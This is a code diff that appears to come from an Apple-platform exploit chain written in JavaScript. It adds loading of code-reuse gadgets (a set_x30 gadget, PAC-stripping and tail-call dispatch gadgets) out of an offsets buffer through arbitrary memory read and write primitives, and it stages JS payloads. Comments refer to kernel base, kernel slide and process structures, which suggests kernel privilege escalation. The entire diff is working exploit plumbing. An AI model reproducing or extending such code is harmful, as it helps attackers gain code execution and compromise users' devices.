@@ -134,6 +134,13 @@
   jsvm_isNAN_fcall_gadget = 0n;
   jsvm_isNAN_fcall_gadget2 = 0n;
   xpac_gadget = 0n;
+  set_x30_gadget = 0n;
+  tcall_RLG = 0n;
+  tcall_CRLG = 0n;
+  tcall_CSSG = 0n;
+  tcall_DSSG = 0n;
+  tcall_X0LG = 0n;
+  tcall_DG = 0n;
   stage1_js = 0n;
   stage2_js = 0n;
   thread_arg = 0n;
@@ -172,6 +179,23 @@
     jsvm_isNAN_fcall_gadget2 = uread64(func_offsets_buffer + idx * 0x8n);
     idx += 1n;
     xpac_gadget = uread64(func_offsets_buffer + idx * 0x8n);
+    idx += 1n;
+    // Skip entries 14-18 (surface_address, kernel_base, kernel_slide, kernproc, our_proc)
+    idx = 19n;
+    set_x30_gadget = uread64(func_offsets_buffer + idx * 0x8n);
+    idx += 1n;
+    tcall_RLG = uread64(func_offsets_buffer + idx * 0x8n);
+    idx += 1n;
+    tcall_CRLG = uread64(func_offsets_buffer + idx * 0x8n);
+    idx += 1n;
+    tcall_CSSG = uread64(func_offsets_buffer + idx * 0x8n);
+    idx += 1n;
+    tcall_DSSG = uread64(func_offsets_buffer + idx * 0x8n);
+    idx += 1n;
+    tcall_X0LG = uread64(func_offsets_buffer + idx * 0x8n);
+    idx += 1n;
+    // Entry 25: tcall_DG (dispatch gadget for tcall chain)
+    tcall_DG = uread64(func_offsets_buffer + idx * 0x8n);
     idx += 1n;
     stage1_js = uread64(js_inputs + 0x00n);
     write64(func_offsets_buffer + 0x3F88n, 0x4242424242424242n); // "BBBB" - all entries read
